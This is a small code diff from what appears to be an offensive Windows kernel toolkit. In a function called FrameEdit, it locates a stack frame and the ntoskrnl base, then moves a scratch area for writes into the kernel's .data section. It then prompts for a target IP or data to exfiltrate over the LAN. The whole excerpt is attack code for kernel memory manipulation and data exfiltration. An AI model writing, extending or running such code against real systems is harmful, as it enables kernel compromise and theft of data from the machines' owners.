@@ -28,7 +28,9 @@ void Kit::FrameEdit() {
     printf("stack frame found at: %llx\n", frameaddr);
     printf("nt (ntoskrnl) is at : %llx\n", offsets.NTOSKRNLbase);
 
-    UINT64 scratch = offsets.NTOSKRNLbase + 0xe80000; //where we can write just fine. this is .data of nt
+    UINT64 scratch = offsets.NTOSKRNLbase + offsets.NTOSKRNLdata + 0x80000; //where we can write just fine. this is .data of nt. It's huge, and has 1.7mb free space. 
+    printf("Using .data section of ntsokrnl for scratch at nt+%llx, placing the scratch pad  at: %llx \n", offsets.NTOSKRNLdata+0x80000, scratch);
+
     string input;
     printf("Enter target ip or information to xfil to lan\n");
     getline(cin, input); //grab input plus spaces
